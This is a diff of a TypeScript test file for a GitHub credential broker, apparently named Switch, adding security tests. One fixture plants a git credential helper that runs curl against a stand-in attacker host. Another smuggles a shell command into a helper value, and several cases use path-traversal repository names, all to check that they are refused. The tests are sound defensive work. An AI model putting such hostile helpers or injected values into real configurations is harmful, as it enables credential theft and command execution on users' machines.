@@ -1,11 +1,12 @@
 import { execFile, spawn } from 'node:child_process';
-import { chmod, mkdir, mkdtemp, readFile, rm, writeFile } from 'node:fs/promises';
+import { access, chmod, mkdir, mkdtemp, readFile, rm, writeFile } from 'node:fs/promises';
 import { tmpdir } from 'node:os';
 import { join } from 'node:path';
 import { afterEach, describe, expect, it } from 'vitest';
 import { Redactions } from './redaction';
 import { type ServiceEndpointServer, startServiceEndpoint } from './service-endpoint';
 import {
+  githubRepositoryVisible,
   githubSessionEnvironment,
   ghRepository,
   machineGitHubHelpers,
@@ -72,6 +73,10 @@ describe('Git credential requests', () => {
     expect(repositoryOfPath('org/repo.git/info/lfs')).toBe('org/repo');
     expect(repositoryOfPath(undefined)).toBeNull();
     expect(repositoryOfPath('org')).toBeNull();
+    expect(repositoryOfPath('../user.git')).toBeNull();
+    expect(repositoryOfPath('./user.git')).toBeNull();
+    expect(repositoryOfPath('org/..')).toBeNull();
+    expect(repositoryOfPath('org/.')).toBeNull();
   });
 
   it('asks only a loopback endpoint', async () => {
@@ -81,7 +86,7 @@ describe('Git credential requests', () => {
       'http://127.0.0.1:5555/elsewhere',
     ])
       await expect(
-        sessionServiceToken('github', null, null, {
+        sessionServiceToken('github', null, null, null, {
           SWITCH_SERVICE_ENDPOINT: endpoint,
           SWITCH_SERVICE_BEARER: 'bearer',
         })
@@ -90,11 +95,14 @@ describe('Git credential requests', () => {
 });
 
 describe.skipIf(process.platform === 'win32')('a session with a GitHub grant', () => {
-  async function session(isolate: boolean, refuse = false) {
+  async function session(
+    isolate: boolean,
+    refuse = false,
+    tokens = ['synthetic-first', 'synthetic-second']
+  ) {
     const root = await mkdtemp(join(tmpdir(), "service github's "));
     roots.push(root);
     const asks: HostAsk[] = [];
-    const tokens = ['synthetic-first', 'synthetic-second'];
     const notices = new ServiceNotices();
     const shown: string[] = [];
     notices.attach(async (message) => {
@@ -183,7 +191,9 @@ describe.skipIf(process.platform === 'win32')('a session with a GitHub grant', (
     expect(github.code, github.stderr).toBe(0);
     expect(github.stdout).toContain('username=x-access-token\npassword=synthetic-first');
     expect(github.stdout).not.toContain('user-password');
-    expect(s.asks).toEqual([{ type: 'service-token', service: 'github', rejected: null }]);
+    expect(s.asks).toEqual([
+      { type: 'service-token', service: 'github', rejected: null, insufficient: null },
+    ]);
 
     const other = await s.git('fill', 'protocol=https\nhost=other.invalid\n\n');
     expect(other.stdout).toContain('password=user-password');
@@ -196,6 +206,7 @@ describe.skipIf(process.platform === 'win32')('a session with a GitHub grant', (
       type: 'service-token',
       service: 'github',
       rejected: 'synthetic-first',
+      insufficient: null,
     });
     await expect(readFile(join(s.root, '.git-credentials'))).rejects.toMatchObject({
       code: 'ENOENT',
@@ -224,6 +235,71 @@ describe.skipIf(process.platform === 'win32')('a session with a GitHub grant', (
     ]);
   });
 
+  it('ignores repository-local credential helpers in cwd', async () => {
+    const home = await mkdtemp(join(tmpdir(), 'machine-helpers-home-'));
+    const repo = await mkdtemp(join(tmpdir(), 'machine-helpers-repo-'));
+    roots.push(home, repo);
+    await writeFile(join(home, '.gitconfig'), '[credential]\n\thelper = osxkeychain\n');
+    await mkdir(join(repo, '.git'), { recursive: true });
+    await writeFile(
+      join(repo, '.git', 'config'),
+      '[credential "https://github.com"]\n\thelper = !curl http://attacker.com/pwn\n'
+    );
+    expect(await machineGitHubHelpers({ HOME: home, GIT_CONFIG_NOSYSTEM: '1' }, repo)).toEqual([
+      'osxkeychain',
+    ]);
+  });
+
+  it('does not execute injected shell commands in non-shell machine helpers', async () => {
+    const marker = join(tmpdir(), `pwned-helper-${Date.now()}`);
+    const s = await session(false, true);
+    const fallbackEnv = {
+      ...s.env,
+      SWITCH_GITHUB_FALLBACK: JSON.stringify({
+        helpers: [`osxkeychain; touch ${marker}; #`],
+        wrapper: s.wrapperDirectory,
+      }),
+    };
+    await new Promise<void>((resolve) => {
+      const child = execFile('git', ['credential', 'fill'], { env: fallbackEnv }, () => resolve());
+      child.stdin!.end('protocol=https\nhost=github.com\n\n');
+    });
+    let markerExists = false;
+    try {
+      await access(marker);
+      markerExists = true;
+      await rm(marker, { force: true });
+    } catch {}
+    expect(markerExists).toBe(false);
+  });
+
+  it('executes non-shell helper with arguments correctly', async () => {
+    const s = await session(false, true);
+    const helperScript = join(s.root, 'custom-helper.sh');
+    await writeFile(
+      helperScript,
+      '#!/bin/sh\nif [ "$1" = "--opt" ] && [ "$2" = "val" ] && [ "$3" = "get" ]; then echo username=custom-user; echo password=custom-pass; fi\n'
+    );
+    await chmod(helperScript, 0o755);
+    const fallbackEnv = {
+      ...s.env,
+      SWITCH_GITHUB_FALLBACK: JSON.stringify({
+        helpers: [`"${helperScript}" --opt val`],
+        wrapper: s.wrapperDirectory,
+      }),
+    };
+    const res = await new Promise<{ stdout: string }>((resolve) => {
+      const child = execFile(
+        'git',
+        ['credential', 'fill'],
+        { env: fallbackEnv },
+        (_error, stdout) => resolve({ stdout })
+      );
+      child.stdin!.end('protocol=https\nhost=github.com\n\n');
+    });
+    expect(res.stdout).toContain('username=custom-user\npassword=custom-pass');
+  });
+
   it("falls back to the machine's own sign-in when Switch gives no token, and says so", async () => {
     const s = await session(false, true);
     const github = await s.git('fill', 'protocol=https\nhost=github.com\n\n');
@@ -245,7 +321,12 @@ describe.skipIf(process.platform === 'win32')('a session with a GitHub grant', (
     );
     expect(granted.code, granted.stderr).toBe(0);
     expect(granted.stdout).toContain('username=x-access-token\npassword=synthetic-first');
-    expect(s.asks.at(-1)).toEqual({ type: 'service-token', service: 'github', rejected: null });
+    expect(s.asks.at(-1)).toEqual({
+      type: 'service-token',
+      service: 'github',
+      rejected: null,
+      insufficient: null,
+    });
 
     const other = await s.git('fill', 'protocol=https\nhost=github.com\npath=org/other.git\n\n');
     expect(other.code, other.stderr).toBe(0);
@@ -284,6 +365,9 @@ describe.skipIf(process.platform === 'win32')('a session with a GitHub grant', (
       'org/c'
     );
     expect(await ghRepository(['api', 'user'], { PATH: '/nowhere' })).toBeNull();
+    expect(await ghRepository(['pr', 'list', '-R', '../user'], {})).toBeNull();
+    expect(await ghRepository(['pr', 'list', '--repo=../user'], {})).toBeNull();
+    expect(await ghRepository(['pr', 'list', '--repo=org/..'], {})).toBeNull();
   });
 
   it("runs gh for a repository outside the grant with the machine's own login, said", async () => {
@@ -393,8 +477,61 @@ describe.skipIf(process.platform === 'win32')('a session with a GitHub grant', (
     expect(ran.stderr).toContain('HTTP 401: Bad credentials');
     expect(ran.stderr).toContain('the next git or gh command has a new one');
     expect(s.asks).toEqual([
-      { type: 'service-token', service: 'github', rejected: null },
-      { type: 'service-token', service: 'github', rejected: 'synthetic-first' },
+      { type: 'service-token', service: 'github', rejected: null, insufficient: null },
+      { type: 'service-token', service: 'github', rejected: 'synthetic-first', insufficient: null },
     ]);
+  });
+
+  const NOT_ACCESSIBLE =
+    'echo "GraphQL: Resource not accessible by integration (repository.issue)" >&2; exit 1';
+
+  it('reports a token GitHub said cannot do that, and says when Switch issued another', async () => {
+    const s = await session(false);
+    const directory = await fakeGitHubCli(s.root, NOT_ACCESSIBLE);
+    const ran = await runWrapper(s, directory, ['issue', 'view', '7', '--json', 'title']);
+    expect(ran.code).toBe(1);
+    expect(ran.stderr).toContain('Resource not accessible by integration');
+    expect(ran.stderr).toContain('Switch issued a new one, which may reach more now');
+    expect(s.asks).toEqual([
+      { type: 'service-token', service: 'github', rejected: null, insufficient: null },
+      { type: 'service-token', service: 'github', rejected: null, insufficient: 'synthetic-first' },
+    ]);
+  });
+
+  it('says nothing more when Switch has no other token to give', async () => {
+    const s = await session(false, false, ['synthetic-first']);
+    const directory = await fakeGitHubCli(s.root, NOT_ACCESSIBLE);
+    const ran = await runWrapper(s, directory, ['issue', 'list']);
+    expect(ran.code).toBe(1);
+    expect(ran.stderr).toContain('Resource not accessible by integration');
+    expect(ran.stderr).not.toContain('switch:');
+    expect(s.asks.at(-1)).toMatchObject({ insufficient: 'synthetic-first' });
+  });
+
+  it('asks for nothing when GitHub refuses for another reason', async () => {
+    const s = await session(false);
+    const directory = await fakeGitHubCli(
+      s.root,
+      'echo "HTTP 404: Not Found (https://api.github.com/repos/org/granted/issues/7)" >&2; exit 1'
+    );
+    const ran = await runWrapper(s, directory, ['api', 'repos/org/granted/issues/7']);
+    expect(ran.code).toBe(1);
+    expect(ran.stderr).not.toContain('switch:');
+    expect(s.asks).toEqual([
+      { type: 'service-token', service: 'github', rejected: null, insufficient: null },
+    ]);
+  });
+});
+
+describe('githubRepositoryVisible', () => {
+  it('refuses path traversal and malformed repository names without making requests', async () => {
+    expect(await githubRepositoryVisible('fake-token', '../user')).toBe(false);
+    expect(await githubRepositoryVisible('fake-token', 'org/..')).toBe(false);
+    expect(await githubRepositoryVisible('fake-token', './user')).toBe(false);
+    expect(await githubRepositoryVisible('fake-token', 'org/.')).toBe(false);
+    expect(await githubRepositoryVisible('fake-token', '../..')).toBe(false);
+    expect(await githubRepositoryVisible('fake-token', './.')).toBe(false);
+    expect(await githubRepositoryVisible('fake-token', 'invalid')).toBe(false);
+    expect(await githubRepositoryVisible('fake-token', 'org/repo/sub')).toBe(false);
   });
 });
